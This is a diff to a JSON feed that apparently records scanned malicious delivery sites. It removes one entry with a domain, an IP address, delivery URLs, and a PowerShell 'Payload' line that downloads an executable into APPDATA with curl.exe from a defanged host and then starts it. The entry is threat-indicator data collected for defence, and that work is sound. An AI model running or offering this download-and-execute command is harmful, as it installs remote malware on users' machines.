@@ -668,29 +668,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxhfmesw01ap0omlv49v3cdr",
     "ScannedAt": "2026-12-10T10:46:31.850000+00:00"
-  },
-  {
-    "UrlDomain": "www.synergos.srl",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "89.46.105.49"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmxhcmb0h019x0oml1qy69j3q",
-    "ScannedAt": "2026-12-10T09:22:28.114000+00:00"
   }
 ]
